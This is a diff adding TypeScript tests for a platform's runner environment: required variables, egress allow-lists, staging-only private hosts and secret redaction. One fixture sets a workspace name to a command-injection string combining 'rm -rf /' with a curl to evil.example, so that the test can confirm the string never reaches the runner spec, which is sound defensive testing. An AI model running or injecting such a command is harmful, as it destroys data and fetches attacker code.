@@ -1,0 +1,234 @@
+/**
+ * PLT-07 step 5: the runner environment. RUN-01's required variables, the egress allow-list and its registrations,
+ * `NEXGILE_EGRESS_PRIVATE_ALLOW` only in staging for the test organisations, no secret-looking value, no value a
+ * person typed, and the starting list kept equal to the desktop sandbox's.
+ */
+import { afterEach, describe, expect, test } from 'bun:test'
+import type { OrgTx } from '@nexgile/db'
+import { DEFAULT_ALLOWED_DOMAINS } from '@nexgile/shared/sandbox'
+import { redactSecretsInText } from '@nexgile/shared/utils/redaction'
+import { loadConfig, TEST_MASTER_KEY, type PlatformConfig } from '../../config.ts'
+import type { Logger } from '../../observability/logger.ts'
+import {
+  egressAllowList,
+  mayReachPrivateTestHosts,
+  newBootstrapToken,
+  registerRunnerEgressHosts,
+  registerWorkspaceEgressHosts,
+  runnerEnv,
+  runnerEnvContext,
+  runnerSpec,
+  STARTING_EGRESS_HOSTS,
+  type RunnerEnvContext,
+} from './env.ts'
+import { DockerRunnerProvider } from './providers/docker.ts'
+import { FakeRunnerProvider } from './providers/fake.ts'
+import type { WorkspaceRow } from './store.ts'
+
+const BASE: Record<string, string> = {
+  DATABASE_URL: 'postgres://u:p@127.0.0.1:5432/db',
+  PLATFORM_MASTER_KEY: TEST_MASTER_KEY,
+  PLATFORM_OIDC_CLIENT_ID: 'nexgile-web',
+}
+const STAGING: Record<string, string> = {
+  ...BASE,
+  NEXGILE_ENV: 'staging',
+  DATABASE_URL: 'postgres://u:p@db.internal:5432/db?sslmode=verify-full',
+  DATABASE_SYSTEM_URL: 'postgres://s:p@db.internal:5432/db?sslmode=verify-full',
+  PLATFORM_PUBLIC_URL: 'https://staging.example.com',
+  PLATFORM_METRICS_TOKEN: 'm'.repeat(32),
+  PLATFORM_ALLOW_LOCAL_KEYS: '1',
+  RUNNER_EGRESS_PRIVATE_ALLOW: 'fake-model.internal:8443',
+}
+
+const REQUIRED = ['NEXGILE_RUNNER_MODE', 'NEXGILE_ENV', 'NEXGILE_WORKSPACE_ID', 'NEXGILE_RUNNER_ID', 'NEXGILE_PLATFORM_URL', 'NEXGILE_RUNNER_TOKEN_ISSUER'] as const
+
+const removers: Array<() => void> = []
+afterEach(() => {
+  for (const remove of removers.splice(0)) remove()
+})
+
+function workspace(over: Partial<WorkspaceRow> = {}): WorkspaceRow {
+  const at = new Date('2026-11-29T12:00:00Z')
+  return {
+    id: '01970000-0000-7000-8000-000000000001',
+    orgId: '01970000-0000-7000-8000-0000000000aa',
+    name: '"; rm -rf / # $(curl evil.example)',
+    ownerUserId: '01970000-0000-7000-8000-0000000000bb',
+    kind: 'interactive',
+    specProjectId: null,
+    nextWakeAt: null,
+    resourceClass: 'small',
+    idleStopMinutes: 30,
+    timeZone: 'Asia/Kolkata',
+    desiredState: 'running',
+    desiredReason: 'api_start',
+    state: 'provisioning',
+    stateReason: 'created',
+    stateChangedAt: at,
+    provider: 'fake',
+    providerRef: null,
+    volumeRef: null,
+    image: null,
+    lastActiveAt: null,
+    restartCount: 0,
+    providerErrors: 0,
+    retryAt: null,
+    createdAt: at,
+    deletedAt: null,
+    ...over,
+  }
+}
+
+function ctx(over: Partial<RunnerEnvContext> = {}): RunnerEnvContext {
+  return { workspace: workspace(), orgSlug: 'acme', orgEgressHosts: [], workspaceEgressHosts: [], runnerInstanceId: '01970000-0000-7000-8000-0000000000cc', ...over }
+}
+
+function docker(config: PlatformConfig): DockerRunnerProvider {
+  const d = config.runners.docker
+  return new DockerRunnerProvider({ env: config.env === 'staging' ? 'development' : config.env, network: d.network, platformUrl: d.platformUrl, bootstrapDir: d.bootstrapDir, devGhCaFile: d.devGhCaFile, exec: async () => ({ code: 0, stdout: '', stderr: '' }) })
+}
+
+/** An `OrgTx` whose one query answers `rows`. */
+function fakeTx(rows: Array<{ slug: string; hosts: unknown }>): OrgTx {
+  return { named: () => async () => rows } as unknown as OrgTx
+}
+
+describe('runnerEnv (PLT-07 step 5)', () => {
+  test("every RUN-01 required variable, with the platform's values, and the settings of step 5", () => {
+    const config = loadConfig({ ...BASE, PLATFORM_PUBLIC_URL: 'http://localhost:5180/' })
+    const env = runnerEnv(config, new FakeRunnerProvider({ runnerPlatformUrl: 'http://127.0.0.1:8081' }), ctx())
+    for (const name of REQUIRED) expect([name, env[name]]).toEqual([name, expect.any(String)])
+    expect(env).toMatchObject({
+      TZ: 'Asia/Kolkata',
+      NEXGILE_RUNNER_MODE: 'platform',
+      NEXGILE_ENV: 'development',
+      NEXGILE_WORKSPACE_ID: '01970000-0000-7000-8000-000000000001',
+      NEXGILE_RUNNER_ID: '01970000-0000-7000-8000-0000000000cc',
+      NEXGILE_PLATFORM_URL: 'http://127.0.0.1:8081',
+      NEXGILE_RUNNER_TOKEN_ISSUER: config.publicUrl,
+      NEXGILE_SOURCE_OAUTH_CALLBACK_URL: 'http://localhost:5180/api/v1/oauth/source-callback',
+      NEXGILE_MANAGED_SETTINGS_FILE: '/run/nexgile/managed-settings.json',
+      NEXGILE_EGRESS_BROWSE_MODE: 'allowlist',
+    })
+    // Kept at the image's defaults (RUN-02 step 4), and no TLS or origin variables from this provider.
+    for (const name of ['NEXGILE_RUNNER_ALLOWED_ORIGINS', 'NEXGILE_CONFIG_DIR', 'HOME', 'NEXGILE_WORKSPACE_ROOT', 'NEXGILE_RPC_TLS_CERT', 'NEXGILE_RUNNER_OTLP_ENDPOINT', 'NEXGILE_EGRESS_PRIVATE_ALLOW']) expect(env).not.toHaveProperty(name)
+  })
+
+  test('the Docker provider: GitHub URLs on loopback become host.docker.internal, others and the browser URLs stay', () => {
+    const config = loadConfig({ ...BASE, GITHUB_API_URL: 'http://127.0.0.1:4110/api/v3', GITHUB_WEB_URL: 'http://127.0.0.1:4110', PLATFORM_PUBLIC_URL: 'http://localhost:5180' })
+    const env = runnerEnv(config, docker(config), ctx())
+    expect(env.GITHUB_API_URL).toBe('http://host.docker.internal:4110/api/v3')
+    expect(env.GITHUB_WEB_URL).toBe('http://host.docker.internal:4110')
+    expect(env.NEXGILE_PLATFORM_URL).toBe('http://host.docker.internal:8081')
+    // A person's browser opens this one, and the issuer is compared as a string: neither is rewritten.
+    expect(env.NEXGILE_SOURCE_OAUTH_CALLBACK_URL).toBe('http://localhost:5180/api/v1/oauth/source-callback')
+    expect(env.NEXGILE_RUNNER_TOKEN_ISSUER).toBe('http://localhost:5180')
+    const real = loadConfig({ ...BASE, GITHUB_API_URL: 'https://api.github.com', GITHUB_WEB_URL: 'https://github.com' })
+    expect(runnerEnv(real, docker(real), ctx())).toMatchObject({ GITHUB_API_URL: 'https://api.github.com', GITHUB_WEB_URL: 'https://github.com' })
+  })
+
+  test('NEXGILE_RUNNER_OTLP_ENDPOINT only when RUNNER_OTLP_ENDPOINT is set', () => {
+    const config = loadConfig({ ...BASE, RUNNER_OTLP_ENDPOINT: 'http://otel-collector:4318' })
+    expect(runnerEnv(config, new FakeRunnerProvider(), ctx()).NEXGILE_RUNNER_OTLP_ENDPOINT).toBe('http://otel-collector:4318')
+    expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx())).not.toHaveProperty('NEXGILE_RUNNER_OTLP_ENDPOINT')
+  })
+
+  test('NEXGILE_EGRESS_PRIVATE_ALLOW: staging and the test organisations only; never in production or development', () => {
+    expect(['nexgile-load-1', 'nexgile-load-eu', 'nexgile-synthetic', 'nexgile-iso-a', 'nexgile-iso-b', 'e2e-', 'e2e-checkout'].every(mayReachPrivateTestHosts)).toBe(true)
+    expect(['acme', 'nexgile', 'nexgile-load', 'nexgile-iso-c', 'nexgile-synthetic-2', 'my-e2e-org', 'E2E-x', ''].some(mayReachPrivateTestHosts)).toBe(false)
+    const staging = loadConfig(STAGING)
+    const fake = new FakeRunnerProvider()
+    expect(runnerEnv(staging, fake, ctx({ orgSlug: 'nexgile-load-3' })).NEXGILE_EGRESS_PRIVATE_ALLOW).toBe('fake-model.internal:8443')
+    expect(runnerEnv(staging, fake, ctx({ orgSlug: 'e2e-run-7' })).NEXGILE_EGRESS_PRIVATE_ALLOW).toBe('fake-model.internal:8443')
+    expect(runnerEnv(staging, fake, ctx({ orgSlug: 'acme' }))).not.toHaveProperty('NEXGILE_EGRESS_PRIVATE_ALLOW')
+    // Development accepts the setting (the local stack may set it) but never passes it on.
+    const dev = loadConfig({ ...BASE, RUNNER_EGRESS_PRIVATE_ALLOW: 'fake-model.internal:8443' })
+    expect(runnerEnv(dev, fake, ctx({ orgSlug: 'nexgile-load-3' }))).not.toHaveProperty('NEXGILE_EGRESS_PRIVATE_ALLOW')
+    // Production refuses the setting at startup; even a config built around that check passes nothing.
+    const production = { ...staging, env: 'production' as const }
+    expect(runnerEnv(production, fake, ctx({ orgSlug: 'nexgile-load-3' }))).not.toHaveProperty('NEXGILE_EGRESS_PRIVATE_ALLOW')
+  })
+
+  test('no value matches a secret pattern of redactSecretsInText, and no value a person typed is in the spec', () => {
+    const config = loadConfig({ ...BASE, RUNNER_OTLP_ENDPOINT: 'http://otel-collector:4318', GITHUB_API_URL: 'http://127.0.0.1:4110/api/v3' })
+    const ws = workspace()
+    const spec = runnerSpec(config, docker(config), ws, { id: '01970000-0000-7000-8000-0000000000dd', image: 'nexgile/cloud-runner:dev' }, ctx({ workspace: ws, orgEgressHosts: ['git.acme.example', 'crates.acme.example:8443'] }))
+    for (const [name, value] of Object.entries(spec.env)) expect([name, redactSecretsInText(value)]).toEqual([name, value])
+    const everything = JSON.stringify({ env: spec.env, labels: spec.labels, image: spec.image, volume: spec.volume })
+    expect(everything).not.toContain(ws.name)
+    expect(everything).not.toContain('rm -rf')
+    expect(everything).not.toContain(spec.bootstrapToken)
+    // The spec's instance id wins over the context's.
+    expect(spec.env.NEXGILE_RUNNER_ID).toBe('01970000-0000-7000-8000-0000000000dd')
+    expect(spec.labels).toEqual({ 'nexgile.org': ws.orgId, 'nexgile.workspace': ws.id, 'nexgile.instance': '01970000-0000-7000-8000-0000000000dd', 'nexgile.managed': '1' })
+    expect(spec.security).toEqual({ profile: 'none' })
+    expect(spec.volume).toEqual({ name: 'data', sizeGiB: 10, mountPath: '/data' })
+  })
+
+  test('every spec has a fresh single-use bootstrap token (32 random bytes, base64url)', () => {
+    const tokens = new Set(Array.from({ length: 50 }, () => newBootstrapToken()))
+    expect(tokens.size).toBe(50)
+    for (const t of tokens) expect(t).toMatch(/^[A-Za-z0-9_-]{43}$/)
+    const config = loadConfig(BASE)
+    const a = runnerSpec(config, new FakeRunnerProvider(), workspace(), { id: '01970000-0000-7000-8000-0000000000d1', image: 'x/y:z' }, ctx())
+    const b = runnerSpec(config, new FakeRunnerProvider(), workspace(), { id: '01970000-0000-7000-8000-0000000000d1', image: 'x/y:z' }, ctx())
+    expect(a.bootstrapToken).not.toBe(b.bootstrapToken)
+  })
+})
+
+describe('the egress allow-list (RUN-09 step 3)', () => {
+  test("the starting list is the desktop sandbox's DEFAULT_ALLOWED_DOMAINS plus the GitHub API and Anthropic", () => {
+    expect([...STARTING_EGRESS_HOSTS]).toEqual([...DEFAULT_ALLOWED_DOMAINS, 'api.github.com', 'api.anthropic.com'])
+    expect(Object.isFrozen(STARTING_EGRESS_HOSTS)).toBe(true)
+  })
+
+  test('order: starting list, organisation, kind, workspace; trimmed, lower-cased, de-duplicated; entries with a comma dropped', () => {
+    removers.push(registerRunnerEgressHosts('interactive', () => ['Kind.Example.com', 'github.com']))
+    const list = egressAllowList(ctx({ orgEgressHosts: [' Git.Acme.Example ', 'pypi.org', '', 'a.example,b.example'], workspaceEgressHosts: ['gitlab.acme.example:8443', 'kind.example.com'] }))
+    expect(list.slice(0, STARTING_EGRESS_HOSTS.length)).toEqual([...STARTING_EGRESS_HOSTS])
+    expect(list.slice(STARTING_EGRESS_HOSTS.length)).toEqual(['git.acme.example', 'kind.example.com', 'gitlab.acme.example:8443'])
+    expect(runnerEnv(loadConfig(BASE), new FakeRunnerProvider(), ctx()).NEXGILE_EGRESS_ALLOWED_DOMAINS.split(',')).toEqual(egressAllowList(ctx()))
+  })
+
+  test("hosts registered for specs_agent reach only agent workspaces, are read at each start, and go when unregistered", () => {
+    let mcp = ['specs-agent.internal:7443']
+    const remove = registerRunnerEgressHosts('specs_agent', () => mcp)
+    removers.push(remove)
+    const agent = ctx({ workspace: workspace({ kind: 'specs_agent' }) })
+    expect(egressAllowList(agent)).toContain('specs-agent.internal:7443')
+    expect(egressAllowList(ctx())).not.toContain('specs-agent.internal:7443')
+    mcp = ['specs-agent.internal:9443']
+    expect(egressAllowList(agent)).toContain('specs-agent.internal:9443')
+    expect(egressAllowList(agent)).not.toContain('specs-agent.internal:7443')
+    remove()
+    expect(egressAllowList(agent)).not.toContain('specs-agent.internal:9443')
+  })
+
+  test('runnerEnvContext: the organisation hosts from settings/egress and every workspace source; a failing source is logged and skipped', async () => {
+    const asked: string[] = []
+    removers.push(
+      registerWorkspaceEgressHosts(async (orgId, workspaceId) => {
+        asked.push(`${orgId}/${workspaceId}`)
+        return ['gitlab.acme.example', 'gitlab2.acme.example:8443']
+      }),
+    )
+    removers.push(
+      registerWorkspaceEgressHosts(async () => {
+        throw new Error('connection refused: postgres://user:hunter2@db.internal/x')
+      }),
+    )
+    const lines: Array<{ msg: string; fields: Record<string, unknown> | undefined }> = []
+    const logger = { warn: (msg: string, fields?: Record<string, unknown>) => lines.push({ msg, fields }) } as unknown as Logger
+    const ws = workspace()
+    const c = await runnerEnvContext(fakeTx([{ slug: 'acme', hosts: ['git.acme.example', 7, null, 'npm.acme.example'] }]), ws, 'inst-1', logger)
+    expect(c).toEqual({ workspace: ws, orgSlug: 'acme', orgEgressHosts: ['git.acme.example', 'npm.acme.example'], workspaceEgressHosts: ['gitlab.acme.example', 'gitlab2.acme.example:8443'], runnerInstanceId: 'inst-1' })
+    expect(asked).toEqual([`${ws.orgId}/${ws.id}`])
+    expect(lines).toHaveLength(1)
+    expect(lines[0]?.fields).toMatchObject({ event: 'runner_egress_source_failed', org_id: ws.orgId, workspace_id: ws.id })
+    expect(String(lines[0]?.fields?.error_message)).not.toContain('hunter2')
+    // No settings row (or no egress settings): no organisation hosts.
+    expect((await runnerEnvContext(fakeTx([{ slug: 'acme', hosts: null }]), ws, 'inst-1')).orgEgressHosts).toEqual([])
+    expect((await runnerEnvContext(fakeTx([]), ws, 'inst-1')).orgSlug).toBe('')
+  })
+})
